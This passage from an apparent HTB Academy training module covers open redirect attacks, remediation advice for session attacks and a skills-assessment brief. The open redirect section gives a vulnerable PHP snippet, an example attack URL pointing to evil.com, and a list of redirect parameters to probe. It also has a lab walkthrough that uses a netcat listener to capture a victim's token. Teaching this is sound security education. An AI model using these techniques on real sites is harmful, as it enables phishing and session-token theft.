+<p>In the next section, we will cover Open Redirect vulnerabilities focusing on attacking a user's session.</p>
+</div></section>
+<section class="lesson" id="section-12" data-section="12"><div class="lesson-kicker">Bagian 12</div><h1>Open Redirect<a class="anchor" href="#section-12" aria-label="Tautan ke bagian ini">#</a></h1><div class="lesson-body"><hr>
+<p>An Open Redirect vulnerability occurs when an attacker can redirect a victim to an attacker-controlled site by abusing a legitimate application's redirection functionality. In such cases, all the attacker has to do is specify a website under their control in a redirection URL of a legitimate website and pass this URL to the victim. As you can imagine, this is possible when the legitimate application's redirection functionality does not perform any kind of validation regarding the websites to which the redirection points. From an attacker's perspective, an open redirect vulnerability can prove extremely useful during the initial access phase since it can lead victims to attacker-controlled web pages through a page that they trust.</p>
+<p>Let us take a look at some code.</p>
+<div class="code-block"><div class="code-head"><span>php</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-php"><span class="hljs-variable">$red</span> = <span class="hljs-variable">$_GET</span>[<span class="hljs-string">'url'</span>];
+<span class="hljs-title function_ invoke__">header</span>(<span class="hljs-string">"Location: "</span> . <span class="hljs-variable">$red</span>);
+</code></pre></div><div class="code-block"><div class="code-head"><span>php</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-php"><span class="hljs-variable">$red</span> = <span class="hljs-variable">$_GET</span>[<span class="hljs-string">'url'</span>];
+</code></pre></div><p>In the line of code above, a variable called <em>red</em> is defined that gets its value from a parameter called <em>url</em>. <em>$_GET</em> is a PHP superglobal variable that enables us to access the <em>url</em> parameter value.</p>
+<div class="code-block"><div class="code-head"><span>php</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-php"><span class="hljs-title function_ invoke__">header</span>(<span class="hljs-string">"Location: "</span> . <span class="hljs-variable">$red</span>);
+</code></pre></div><p>The Location response header indicates the URL to redirect a page to. The line of code above sets the location to the value of <em>red</em>, without any validation. We are facing an Open Redirect vulnerability here.</p>
+<p>The malicious URL an attacker would send leveraging the Open Redirect vulnerability would look as follows: <code>trusted.site/index.php?url=https://evil.com</code></p>
+<p>Make sure you check for the following URL parameters when bug hunting, you'll often see them in login pages. Example: <code>/login.php?redirect=dashboard</code></p>
+<ul>
+<li>?url=</li>
+<li>?link=</li>
+<li>?redirect=</li>
+<li>?redirecturl=</li>
+<li>?redirect_uri=</li>
+<li>?return=</li>
+<li>?return_to=</li>
+<li>?returnurl=</li>
+<li>?go=</li>
+<li>?goto=</li>
+<li>?exit=</li>
+<li>?exitpage=</li>
+<li>?fromurl=</li>
+<li>?fromuri=</li>
+<li>?redirect_to=</li>
+<li>?next=</li>
+<li>?newurl=</li>
+<li>?redir=</li>
+</ul>
+<hr>
+<h2 id="section-12-h2-1" class="anchored">Open Redirect Example</h2>
+<p>Proceed to the end of this section and click on <code>Click here to spawn the target system!</code> or the <code>Reset Target</code> icon. Use the provided Pwnbox or a local VM with the supplied VPN key to reach the target application and follow along. Don't forget to configure the specified vhost (<code>oredirect.htb.net</code>) to access the application.</p>
+<p>Navigate to <code>oredirect.htb.net</code>. You will come across a URL of the below format:</p>
+<p><code>http://oredirect.htb.net/?redirect_uri=/complete.html&amp;token=&lt;RANDOM TOKEN ASSIGNED BY THE APP&gt;</code></p>
+<p>If you enter an email account, you will notice that the application is eventually making a POST request to the page specified in the <em>redirect_uri</em> parameter. A <em>token</em> is also included in the POST request. This token could be a session or anti-CSRF token and, therefore, useful to an attacker.</p>
+<p><img class="md-image" src="../../assets/media/9e/9ed3d4f23062dd45.webp" alt="Browser window showing 'Thanks for completing the form!' with network request details." width="1031" height="511" loading="lazy" decoding="async" data-full="../../assets/media/9e/9ed3d4f23062dd45.webp" data-caption="Browser window showing 'Thanks for completing the form!' with network request details."></p>
+<p>Let us test if we can control the site where the <em>redirect_uri</em> parameter points to. In other words, let us check if the application performs the redirection without any kind of validation (Open Redirect).</p>
+<p>We can test that as follows.</p>
+<p>First, let us set up a Netcat listener.</p>
+<div class="code-block"><div class="code-head"><span>shell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-shell">nc -lvnp 1337
+</code></pre></div><p>Copy the entire URL where you landed after navigating to <code>oredirect.htb.net</code>. It should be a URL of the below format:</p>
+<p><code>http://oredirect.htb.net/?redirect_uri=/complete.html&amp;token=&lt;RANDOM TOKEN ASSIGNED BY THE APP&gt;</code></p>
+<p>Then, edit this URL as follows.</p>
+<p><code>http://oredirect.htb.net/?redirect_uri=http://&lt;VPN/TUN Adapter IP&gt;:PORT&amp;token=&lt;RANDOM TOKEN ASSIGNED BY THE APP&gt;</code></p>
+<p><code>&lt;RANDOM TOKEN ASSIGNED BY THE APP&gt;</code> &lt;-- Replace this with the token that is assigned automatically by the application.</p>
+<p>Open a <code>New Private Window</code> and navigate to the link above to simulate the victim.</p>
+<p>When the victim enters their email, we notice a connection being made to our listener. The application is indeed vulnerable to Open Redirect. Not only that, but the captured request also includes the token!</p>
+<p><img class="md-image" src="../../assets/media/2e/2ec05589df0ac66e.webp" alt="Terminal showing HTTP POST request with email and token details." width="773" height="541" loading="lazy" decoding="async" data-full="../../assets/media/2e/2ec05589df0ac66e.webp" data-caption="Terminal showing HTTP POST request with email and token details."></p>
+<p>Open redirect vulnerabilities are usually exploited by attackers to create legitimate-looking phishing URLs. As we just witnessed, though, when a redirection functionality involves user tokens (regardless of GET or POST being used), attackers can also exploit open redirect vulnerabilities to obtain user tokens.</p>
+<p>The following section will provide some prevention advice related to the covered vulnerabilities.</p>
+</div></section>
+<section class="lesson" id="section-13" data-section="13"><div class="lesson-kicker">Bagian 13</div><h1>Remediation Advice<a class="anchor" href="#section-13" aria-label="Tautan ke bagian ini">#</a></h1><div class="lesson-body"><hr>
+<p>Even during bug bounty hunting, it is essential to share remediation advice. Knowing how to remediate a vulnerability does help not only the client but also ourselves since we may quickly suspect the existence of a vulnerability by noticing the lack of a related security measure.</p>
+<p>So dedicate some time to studying how the vulnerabilities you are aware of can be remediated, as this can make you even more competitive.</p>
+<hr>
+<h2 id="section-13-h2-1" class="anchored">Remediating Session Hijacking</h2>
+<p>It is pretty challenging to counter session hijacking since a valid session identifier grants access to an application by design. User session monitoring/anomaly detection solutions can detect session hijacking. It is a safer bet to counter session hijacking by trying to eliminate all vulnerabilities covered in this module.</p>
+<hr>
+<h2 id="section-13-h2-2" class="anchored">Remediating Session Fixation</h2>
+<p>Ideally, session fixation can be remediated by generating a new session identifier upon an authenticated operation. Simply invalidating any pre-login session identifier and generating a new one post-login should be enough.</p>
+<p>As already mentioned, the established programming technologies contain built-in functions and utilize libraries for session management purposes. There is no need for custom implementations to remediate session fixation. Find some examples below:</p>
+<hr>
+<h3 id="section-13-h3-1" class="anchored">PHP</h3>
+<div class="code-block"><div class="code-head"><span>php</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-php"><span class="hljs-title function_ invoke__">session_regenerate_id</span>(<span class="hljs-keyword">bool</span> <span class="hljs-variable">$delete_old_session</span> = <span class="hljs-literal">false</span>): <span class="hljs-keyword">bool</span>
+</code></pre></div><p>The above updates the current session identifier with a newly generated one. The current session information is kept. Please refer to the following resource for more in-depth details: <a href="https://www.php.net/manual/en/function.session-regenerate-id.php" target="_blank" rel="noopener noreferrer">session_regenerate_id</a></p>
+<hr>
+<h3 id="section-13-h3-2" class="anchored">Java</h3>
+<div class="code-block"><div class="code-head"><span>java</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-java">...
+session.invalidate();
+session = request.getSession(<span class="hljs-literal">true</span>);
+...
+</code></pre></div><p>The above invalidates the current session and gets a new session from the request object.</p>
+<p>Please refer to the following resource for more in-depth details: <a href="https://docs.oracle.com/cd/E19146-01/819-2634/6n4tl5kmm/index.html" target="_blank" rel="noopener noreferrer">Using Sessions</a></p>
+<hr>
+<h3 id="section-13-h3-3" class="anchored">.NET</h3>
+<div class="code-block"><div class="code-head"><span>text</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-text"><span class="hljs-meta prompt_">...</span>
+Session.Abandon();
+<span class="hljs-meta prompt_">...</span>
+</code></pre></div><p>For session invalidation purposes, the .NET framework utilizes <em>Session.Abandon()</em>, but there is a caveat. Session.Abandon() is not sufficient for this task. Microsoft states that "When you abandon a session, the session ID cookie is not removed from the browser of the user. Therefore, as soon as the session has been abandoned, any new requests to the same application will use the same session ID but will have a new session state instance." So, to address session fixation holistically, one needs to utilize <em>Session.Abandon()</em> and overwrite the cookie header or implement more complex cookie-based session management by enriching the information held within and cookie and performing server-side checks.</p>
+<hr>
+<h2 id="section-13-h2-3" class="anchored">Remediating XSS</h2>
+<p>Ideally, XSS can be remediated by following the below secure coding practices:</p>
+<p><strong>Validation of user input</strong></p>
+<p>The application should validate every input received immediately upon receiving it. Input validation should be performed on the server-side, using a positive approach (limit the permitted input characters to characters that appear in a whitelist), instead of a negative approach (preventing the usage of characters that appear in a blacklist), since the positive approach helps the programmer avoid potential flaws that result from mishandling potentially malicious characters. Input validation implementation must include the following validation principles in the following order:</p>
+<ul>
+<li>Verify the existence of actual input, do not accept null or empty values when the input is not optional.</li>
+<li>Enforce input size restrictions. Make sure the input’s length is within the expected range.</li>
+<li>Validate the input type, make sure the data type received is, in fact, the type expected, and store the input in a variable of the designated type (strongly defined variable).</li>
+<li>Restrict the input range of values. The input’s value should be within the acceptable range of values for the input’s role in the application.</li>
+<li>Sanitize special characters, unless there is a unique functional need, the input character set should be limited to [a-z], [A-Z] and [0-9]</li>
+<li>Ensure logical input compliance.</li>
+</ul>
+<p><strong>HTML encoding to user-controlled output</strong></p>
+<p>The application should encode user-controlled input in the following cases:</p>
+<ul>
+<li>Prior to embedding user-controlled input within browser targeted output.</li>
+<li>Prior to documenting user-controlled input into log files (to prevent malicious scripts from affecting administrative users who view the logs through a web interface)</li>
+</ul>
+<p>The following inputs match the user-controlled criteria:</p>
+<ul>
+<li>Dynamic values that originate directly from user input (for example, GET, POST, COOKIE, HEADER, FILE UPLOAD, and QUERYSTRING values)</li>
+<li>User-controlled data repository values (database, log, files, etc.)</li>
+<li>Session values originated directly from user input or user-controlled data repository values.</li>
+<li>Values received from external entities (machines or human-controlled)</li>
+<li>Any other value which could have been affected by the user.</li>
+<li>The encoding process should verify that input matching the given criteria will be processed through a data sanitization component, which will replace non-alphanumerical characters in their HTML representation before including these values in the output sent to the user or the log file. This operation ensures that every script will be presented to the user rather than executed in the user’s browser.</li>
+</ul>
+<p><strong>Additional instructions:</strong></p>
+<ul>
+<li>Do not embed user input into client-side scripts. Values deriving from user input should not be directly embedded as part of an HTML tag, script tag (JS/VBS), HTML event, or HTML property.</li>
+<li>Complimentary instructions for protecting the application against cross-site scripting can be found at the following URL: <a href="https://www.owasp.org/index.php/XSS_(Cross_Site_Scripting)_Prevention_Cheat_Sheet" target="_blank" rel="noopener noreferrer">Cross Site Scripting Prevention Cheat Sheet</a></li>
+<li>A list of HTML encoded character representations can be found at the following URL: <a href="http://www.degraeve.com/reference/specialcharacters.php" target="_blank" rel="noopener noreferrer">Special Characters in HTML</a></li>
+</ul>
+<p>Please also note that Content-Security-Policy (CSP) headers significantly reduce the risk and impact of XSS attacks in modern browsers by specifying a whitelist in the HTTP response headers, which dictate the HTTP response body can do. Please refer to the following resource for more in-depth details around CSP: <a href="https://developers.google.com/web/fundamentals/security/csp" target="_blank" rel="noopener noreferrer">Content Security Policy </a></p>
+<p>Before we continue, let us also remind you that cookies should be marked as HTTPOnly for XSS attacks to not be able to capture them. Bypasses exist, but they are out of this module's scope.</p>
+<hr>
+<h2 id="section-13-h2-4" class="anchored">Remediating CSRF</h2>
+<p>It is recommended that whenever a request is made to access each function, a check should be done to ensure the user is authorized to perform that action.</p>
+<p>The preferred way to reduce the risk of a Cross-Site Request Forgery (CSRF) vulnerability is to modify session management mechanisms and implement additional, randomly generated, and non-predictable security tokens (a.k.a Synchronizer Token Pattern) or responses to each HTTP request related to sensitive operations.</p>
+<p>Other mechanisms that can impede the ease of exploitation include:
+Referrer header checking.
+Performing verification on the order in which pages are called.
+Forcing sensitive functions to confirm information received (two-step operation) – although none of these are effective as a defense in isolation and should be used in conjunction with the random token mentioned above.</p>
+<p>In addition to the above, explicitly stating cookie usage with the SameSite attribute can also prove an effective anti-CSRF mechanism.</p>
+<p>Please refer to the following resource for more in-depth details around SameSite cookies: <a href="https://web.dev/samesite-cookies-explained/" target="_blank" rel="noopener noreferrer">SameSite cookies explained</a></p>
+<hr>
+<h2 id="section-13-h2-5" class="anchored">Remediating Open Redirect</h2>
+<p>The safe use of redirects and forwards can be done in several ways:</p>
+<ul>
+<li>Do not use user-supplied URLs (or partial URL elements) and have methods to strictly validate the URL.</li>
+<li>If user input cannot be avoided, ensure that the supplied value is valid, appropriate for the application, and is authorized for the user.</li>
+<li>It is recommended that any destination input be mapped to a value rather than the actual URL or portion of the URL and that server-side code translates this value to the target URL.</li>
+<li>Sanitize input by creating a list of trusted URLs (lists of hosts or a regex).</li>
+<li>Force all redirects to first go through a page notifying users that they are being redirected from your site and require them to click a link to confirm (a.k.a Safe Redirect).</li>
+</ul>
+</div></section>
+<section class="lesson" id="section-14" data-section="14"><div class="lesson-kicker">Bagian 14</div><h1>Session Security - Skills Assessment<a class="anchor" href="#section-14" aria-label="Tautan ke bagian ini">#</a></h1><div class="lesson-body"><hr>
+<p>You are currently participating in a bug bounty program.</p>
+<ul>
+<li>The only URL in scope is <code>http://minilab.htb.net</code></li>
+<li>Attacking end-users through client-side attacks is in scope for this particular bug bounty program.</li>
+<li>Test account credentials:
+<ul>
+<li>Email: heavycat106</li>
+<li>Password: rocknrol</li>
+</ul>
+</li>
+<li>Through dirbusting, you identified the following endpoint <code>http://minilab.htb.net/submit-solution</code></li>
+</ul>
+<p>Find a way to hijack an admin's session. Once you do that, answer the two questions below.</p>
+</div></section>
+  </article>
+  <aside class="toc" aria-label="Daftar isi modul">
+    <div class="toc-head"><span>Daftar isi</span><span class="toc-count">14 bagian</span></div>
+      <div class="toc-filter"><svg class="icon " viewBox="0 0 24 24" aria-hidden="true" focusable="false"><circle cx="11" cy="11" r="7"/><path d="m20 20-4-4"/></svg><input type="search" id="toc-filter" placeholder="Cari bagian…" aria-label="Cari bagian"></div>
+      <ol class="toc-list" id="toc-list"><li><a href="#section-1" data-toc-link="section-1"><span class="toc-num">01</span><span>Introduction to Sessions</span></a><ol class="toc-sub"><li><a href="#section-1-h2-1" data-toc-link="section-1-h2-1">Session Identifier Security</a></li><li><a href="#section-1-h2-2" data-toc-link="section-1-h2-2">Session Attacks</a></li><li><a href="#section-1-h2-3" data-toc-link="section-1-h2-3">Module Targets</a></li></ol></li><li><a href="#section-2" data-toc-link="section-2"><span class="toc-num">02</span><span>Session Hijacking</span></a><ol class="toc-sub"><li><a href="#section-2-h2-1" data-toc-link="section-2-h2-1">Session Hijacking Example</a></li></ol></li><li><a href="#section-3" data-toc-link="section-3"><span class="toc-num">03</span><span>Session Fixation</span></a><ol class="toc-sub"><li><a href="#section-3-h2-1" data-toc-link="section-3-h2-1">Session Fixation Example</a></li></ol></li><li><a href="#section-4" data-toc-link="section-4"><span class="toc-num">04</span><span>Obtaining Session Identifiers without User Interaction</span></a><ol class="toc-sub"><li><a href="#section-4-h2-1" data-toc-link="section-4-h2-1">Obtaining Session Identifiers via Traffic Sniffing</a></li><li><a href="#section-4-h2-2" data-toc-link="section-4-h2-2">Obtaining Session Identifiers Post-Exploitation (Web Server Access)</a></li><li><a href="#section-4-h2-3" data-toc-link="section-4-h2-3">Obtaining Session Identifiers Post-Exploitation (Database Access)</a></li></ol></li><li><a href="#section-5" data-toc-link="section-5"><span class="toc-num">05</span><span>Cross-Site Scripting (XSS)</span></a><ol class="toc-sub"><li><a href="#section-5-h2-1" data-toc-link="section-5-h2-1">Obtaining session cookies through XSS</a></li><li><a href="#section-5-h2-2" data-toc-link="section-5-h2-2">Obtaining session cookies via XSS (Netcat edition)</a></li></ol></li><li><a href="#section-6" data-toc-link="section-6"><span class="toc-num">06</span><span>Cross-Site Request Forgery (CSRF or XSRF)</span></a><ol class="toc-sub"><li><a href="#section-6-h2-1" data-toc-link="section-6-h2-1">Cross-Site Request Forgery Example</a></li></ol></li><li><a href="#section-7" data-toc-link="section-7"><span class="toc-num">07</span><span>Cross-Site Request Forgery (GET-based)</span></a></li><li><a href="#section-8" data-toc-link="section-8"><span class="toc-num">08</span><span>Cross-Site Request Forgery (POST-based)</span></a></li><li><a href="#section-9" data-toc-link="section-9"><span class="toc-num">09</span><span>XSS &amp; CSRF Chaining</span></a></li><li><a href="#section-10" data-toc-link="section-10"><span class="toc-num">10</span><span>Exploiting Weak CSRF Tokens</span></a></li><li><a href="#section-11" data-toc-link="section-11"><span class="toc-num">11</span><span>Additional CSRF Protection Bypasses</span></a><ol class="toc-sub"><li><a href="#section-11-h2-1" data-toc-link="section-11-h2-1">Null Value</a></li><li><a href="#section-11-h2-2" data-toc-link="section-11-h2-2">Random CSRF Token</a></li><li><a href="#section-11-h2-3" data-toc-link="section-11-h2-3">Use Another Session’s CSRF Token</a></li><li><a href="#section-11-h2-4" data-toc-link="section-11-h2-4">Request Method Tampering</a></li><li><a href="#section-11-h2-5" data-toc-link="section-11-h2-5">Delete the CSRF token parameter or send a blank token</a></li><li><a href="#section-11-h2-6" data-toc-link="section-11-h2-6">Session Fixation &gt; CSRF</a></li><li><a href="#section-11-h2-7" data-toc-link="section-11-h2-7">Anti-CSRF Protection via the Referer Header</a></li><li><a href="#section-11-h2-8" data-toc-link="section-11-h2-8">Bypass the Regex</a></li></ol></li><li><a href="#section-12" data-toc-link="section-12"><span class="toc-num">12</span><span>Open Redirect</span></a><ol class="toc-sub"><li><a href="#section-12-h2-1" data-toc-link="section-12-h2-1">Open Redirect Example</a></li></ol></li><li><a href="#section-13" data-toc-link="section-13"><span class="toc-num">13</span><span>Remediation Advice</span></a><ol class="toc-sub"><li><a href="#section-13-h2-1" data-toc-link="section-13-h2-1">Remediating Session Hijacking</a></li><li><a href="#section-13-h2-2" data-toc-link="section-13-h2-2">Remediating Session Fixation</a></li><li><a href="#section-13-h2-3" data-toc-link="section-13-h2-3">Remediating XSS</a></li><li><a href="#section-13-h2-4" data-toc-link="section-13-h2-4">Remediating CSRF</a></li><li><a href="#section-13-h2-5" data-toc-link="section-13-h2-5">Remediating Open Redirect</a></li></ol></li><li><a href="#section-14" data-toc-link="section-14"><span class="toc-num">14</span><span>Session Security - Skills Assessment</span></a></li></ol>
+    <div class="toc-foot"><span><svg class="icon " viewBox="0 0 24 24" aria-hidden="true" focusable="false"><circle cx="12" cy="12" r="9"/><path d="M12 11v5"/><path d="M12 8h.01"/></svg> Daftar isi mengikuti posisi baca Anda.</span></div>
+  </aside>
+</div>
+
+<nav class="module-nav" aria-label="Navigasi modul">
+  <a class="module-nav-link prev" href="../server-side-attacks/"><span><svg class="icon " viewBox="0 0 24 24" aria-hidden="true" focusable="false"><path d="M19 12H5"/><path d="m11 18-6-6 6-6"/></svg> Sebelumnya</span><strong>Server-side Attacks</strong></a>
+  <a class="module-nav-link next" href="../shells-and-payloads/"><span>Berikutnya <svg class="icon " viewBox="0 0 24 24" aria-hidden="true" focusable="false"><path d="M5 12h14"/><path d="m13 6 6 6-6 6"/></svg></span><strong>Shells &amp; Payloads</strong></a>
+</nav>
+    </main>
+    <footer class="site-footer">
+      <span>HTB Academy Library · arsip pembelajaran cybersecurity</span>
+      <span><svg class="icon " viewBox="0 0 24 24" aria-hidden="true" focusable="false"><path d="M6 3h12v18l-6-4-6 4z"/></svg> Bookmark disimpan di browser ini</span>
+    </footer>
+  </div>
+</div>
+
+<div class="search-modal" id="search-modal" hidden>
+  <div class="search-backdrop" data-search-close></div>
+  <div class="search-panel" role="dialog" aria-modal="true" aria-labelledby="search-title">
+    <div class="search-head">
+      <svg class="icon " viewBox="0 0 24 24" aria-hidden="true" focusable="false"><circle cx="11" cy="11" r="7"/><path d="m20 20-4-4"/></svg>
+      <input id="search-input" type="search" placeholder="Cari modul, topik, atau isi materi…" autocomplete="off" spellcheck="false" aria-label="Cari modul, topik, atau isi materi">
+      <button class="icon-btn" type="button" data-search-close aria-label="Tutup pencarian"><svg class="icon " viewBox="0 0 24 24" aria-hidden="true" focusable="false"><path d="M6 6l12 12"/><path d="M18 6 6 18"/></svg></button>
+    </div>
+    <div class="search-body" id="search-results">
+      <div class="search-hint"><span>Ketik minimal 2 karakter.</span><span><kbd>↑</kbd><kbd>↓</kbd> navigasi <kbd>Enter</kbd> buka</span></div>
+    </div>
+    <div class="search-foot">Pencarian mencakup seluruh modul dan judul bagian materi.</div>
+  </div>
+</div>
+
+<div class="lightbox" id="lightbox" hidden>
+  <div class="lightbox-backdrop" data-lightbox-close></div>
+  <figure class="lightbox-figure">
+    <button class="icon-btn lightbox-close" type="button" data-lightbox-close aria-label="Tutup gambar"><svg class="icon " viewBox="0 0 24 24" aria-hidden="true" focusable="false"><path d="M6 6l12 12"/><path d="M18 6 6 18"/></svg></button>
+    <img id="lightbox-img" alt="">
+    <figcaption><span id="lightbox-caption"></span><a id="lightbox-download" href="#" download><svg class="icon " viewBox="0 0 24 24" aria-hidden="true" focusable="false"><path d="M12 3v12"/><path d="m7 10 5 5 5-5"/><path d="M4 21h16"/></svg> Unduh gambar</a></figcaption>
+  </figure>
+</div>
+
+<script src="../../assets/js/catalog.js"></script>
+<script src="../../assets/js/app.js"></script>
+</body>
+</html>
